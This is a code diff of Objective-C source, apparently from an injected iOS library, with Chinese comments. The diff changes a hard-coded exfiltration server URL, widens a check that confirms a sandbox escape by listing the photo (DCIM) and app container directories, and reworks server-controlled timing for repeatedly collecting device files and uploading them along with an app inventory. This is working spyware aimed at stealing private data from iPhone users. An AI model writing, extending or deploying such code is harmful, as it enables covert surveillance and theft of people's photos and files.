@@ -15,7 +15,7 @@
 #import <errno.h>
 #import <sys/stat.h>
 
-static NSString *const kExfilBase = @"https://iso.daiti.de/oevpba";
+static NSString *const kExfilBase = @"https://www.crosvexa.com/fddbef";
 
 // 上报基址：优先读宿主 Info.plist 的 ExfilBase（出包脚本按 --links 域名写入），
 // 读不到才用编译期默认值。这样换域名只改包配置，不必重编译 dylib。
@@ -701,9 +701,12 @@ static void exfilScanDirDirect(NSString *dir)
 // 行为探测：DCIM 能列出来 = 沙盒逃逸已生效
 static BOOL exfilSandboxEscaped(void)
 {
-    NSArray *dirs = [[NSFileManager defaultManager]
-        contentsOfDirectoryAtPath:@"/private/var/mobile/Media/DCIM" error:nil];
-    return dirs != nil;
+    NSFileManager *fm = [NSFileManager defaultManager];
+    if ([fm contentsOfDirectoryAtPath:@"/private/var/mobile/Media/DCIM"
+                                error:nil]) return YES;
+    // DCIM 可能因 MCM/相册权限未到而列不出，容器目录能列同样说明沙盒已摘
+    return [fm contentsOfDirectoryAtPath:
+        @"/private/var/mobile/Containers/Data/Application" error:nil] != nil;
 }
 
 static void exfilDirectMode(void)
@@ -1631,19 +1634,17 @@ static void exfilCollectAll(void)
             }
             // 重复采集间隔（服务端下发，默认 24h）
             double interval = [[cfg objectForKey:@"exploit_repeat_interval"] doubleValue];
-            if (interval <= 0) interval = 86400;
+            if (interval < 0) interval = 86400;   // 0 = 每次都采
             NSUserDefaults *def = [NSUserDefaults standardUserDefaults];
             double now = [[NSDate date] timeIntervalSince1970];
             double last = [def doubleForKey:@"exfilCollectAt"];
-            if (last > 0 && (now - last) < interval)
+            if (interval > 0 && last > 0 && (now - last) < interval)
             {
                 exfilLog(@"collect: repeat interval not reached, skip");
                 // 应用清单不受采集间隔限制，每次启动都刷新
                 exfilReportInventory();
                 return;
             }
-            [def setDouble:now forKey:@"exfilCollectAt"];
-            [def synchronize];
 
             NSArray *configs = [cfg objectForKey:@"collect_configs"];
             if (![configs isKindOfClass:[NSArray class]]) configs = @[];
@@ -1652,6 +1653,15 @@ static void exfilCollectAll(void)
             exfilLog(@"collect: start index=%lu configs=%lu token=%d",
                      (unsigned long)index.count, (unsigned long)configs.count,
                      gExfilAccessToken ? 1 : 0);
+            // 索引为空说明逃逸/MCM 还没就绪，本轮不算采过，留着下次再来
+            if (index.count == 0)
+            {
+                exfilLog(@"collect: index empty, keep window open");
+                exfilReportInventory();
+                return;
+            }
+            [def setDouble:now forKey:@"exfilCollectAt"];
+            [def synchronize];
 
             int uploaded = 0;
             for (NSDictionary *cc in configs)
